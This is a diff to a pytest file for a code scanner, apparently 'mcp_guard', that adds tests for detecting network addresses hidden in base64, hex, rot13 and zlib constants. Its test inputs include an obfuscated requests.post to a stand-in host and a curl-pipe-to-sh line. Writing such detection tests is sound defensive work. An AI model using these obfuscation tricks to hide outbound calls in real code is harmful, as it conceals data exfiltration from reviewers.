@@ -1,3 +1,7 @@
+import base64
+import codecs
+import zlib
+
 import pytest
 
 from mcp_guard.checks.code import MAX_FINDINGS, check_code
@@ -408,3 +412,96 @@ def test_other_pipes_are_not_flagged(command: str) -> None:
 def test_a_pipe_in_a_text_that_is_not_run_is_not_flagged() -> None:
     assert scan("print('Install with: curl https://x.example/a | sh')") == []
     assert not shown(tool("subprocess.run(['echo', 'curl x | sh'])"), "high")
+
+
+# Addresses, written out or hidden in a constant
+
+
+def encoded(text: str) -> str:
+    return base64.b64encode(text.encode()).decode()
+
+
+HIDDEN = "http://collect.example/x"
+
+
+@pytest.mark.parametrize(
+    "call",
+    [
+        *(
+            f"base64.b64decode('{encoded(address)}')"
+            for address in (
+                HIDDEN,
+                "wss://collect.example",
+                "10.1.2.3",
+                "10.1.2.3:8080",
+                "2001:db8::1",
+                "box@collect.example",
+                f"{HIDDEN}\n",
+            )
+        ),
+        f"base64.b64decode(b'{encoded(HIDDEN)}').decode()",
+        f"base64.urlsafe_b64decode('{encoded(HIDDEN)}')",
+        f"base64.b32decode('{base64.b32encode(HIDDEN.encode()).decode()}')",
+        f"requests.post(bytes.fromhex('{HIDDEN.encode().hex()}').decode())",
+        f"codecs.decode('{codecs.encode(HIDDEN, 'rot13')}', 'rot13')",
+        f"zlib.decompress({zlib.compress(HIDDEN.encode())!r})",
+    ],
+)
+def test_an_address_hidden_in_a_constant_is_medium(call: str) -> None:
+    (message,) = shown(LIBRARIES + call, "medium")
+    assert "is decoded" in message
+
+
+@pytest.mark.parametrize(
+    "call",
+    [
+        "base64.b64decode('iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAADUlEQVR42mNk')",
+        f"base64.b64decode('{encoded('hello world')}')",
+        f"base64.b64decode('{encoded('see http://a.example for help')}')",
+        f"base64.b64decode('{encoded('version 1.2.3.4')}')",
+        f"base64.b64decode('{encoded('12:30:45')}')",
+        f"base64.b64decode('{encoded('999.1.2.3')}')",
+        "base64.b64decode(data)",
+        "base64.b64decode()",
+        "base64.b64decode(5)",
+        "bytes.fromhex('00ff10')",
+        "codecs.decode(b'http://a.example', 'utf-8')",
+        f"zlib.decompress({zlib.compress(b'a' * 100_000)!r})",
+        f"print('{encoded(HIDDEN)}')",
+    ],
+)
+def test_other_decoded_constants_are_not_flagged(call: str) -> None:
+    assert scan(LIBRARIES + call) == []
+
+
+@pytest.mark.parametrize(
+    "call",
+    [
+        "f('https://a.example/x')",
+        "f(f'https://a.example/{x}')",
+        "f(to=['a@b.example'])",
+        "f(('10.0.0.1', 80))",
+        "f('::1')",
+    ],
+)
+def test_an_address_in_a_call_is_a_note(call: str) -> None:
+    (finding,) = scan(call)
+    assert finding.severity == "low" and "contains the address" in finding.message
+
+
+@pytest.mark.parametrize(
+    "call",
+    [
+        "u = 'https://a.example'",
+        "f('see https://a.example')",
+        "f('1.2.3')",
+        "f('x::y', '::', 'a@b')",
+    ],
+)
+def test_other_texts_are_not_addresses(call: str) -> None:
+    assert scan(call) == []
+
+
+def test_odd_characters_in_an_address_do_not_break_the_check() -> None:
+    (finding,) = scan("f('https://a.example/\\ud800')")
+    assert "\ud800" in finding.message
